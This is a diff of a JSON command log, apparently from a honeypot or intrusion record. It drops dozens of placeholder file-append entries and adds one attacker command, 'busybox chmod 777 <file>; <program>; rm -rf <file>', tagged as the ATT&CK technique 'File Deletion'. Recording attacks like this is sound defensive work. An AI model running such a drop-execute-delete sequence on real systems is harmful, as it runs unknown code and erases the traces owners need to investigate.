-        "seq": 151,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 26,
-        "at": "2026-12-13T21:14:50Z"
-      },
-      {
-        "seq": 152,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:50Z"
-      },
-      {
-        "seq": 153,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 35,
-        "at": "2026-12-13T21:14:50Z"
-      },
-      {
-        "seq": 154,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 36,
-        "at": "2026-12-13T21:14:50Z"
-      },
-      {
-        "seq": 155,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 34,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 156,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 157,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 38,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 158,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 159,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 160,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 49,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 161,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 1,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 162,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 163,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 164,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 26,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 165,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 166,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 167,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 27,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 168,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 42,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 169,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 170,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 35,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 171,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 39,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 172,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 26,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 173,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 24,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 174,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 48,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 175,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 26,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 176,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 26,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 177,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 46,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 178,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 179,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 26,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 180,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 23,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 181,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 27,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 182,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 24,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 183,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 184,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 46,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 185,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 186,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 27,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 187,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 23,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 188,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 26,
-        "at": "2026-12-13T21:14:51Z"
-      },
-      {
-        "seq": 189,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 190,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 27,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 191,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 44,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 192,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 29,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 193,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 22,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 194,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 49,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 195,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 196,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 25,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 197,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 48,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 198,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 29,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 199,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 23,
-        "at": "2026-12-13T21:14:52Z"
-      },
-      {
-        "seq": 200,
-        "command": "<program> <text> >> <file>",
-        "since_prev_ms": 46,
-        "at": "2026-12-13T21:14:52Z"
+        "command": "busybox chmod 777 <file>; <program>; rm -rf <file>",
+        "since_prev_ms": 341,
+        "at": "2026-12-12T22:28:19Z",
+        "technique_id": "T1070.004",
+        "technique": "File Deletion"
       }
     ],
-    "truncated": true
+    "truncated": false
   }
 }
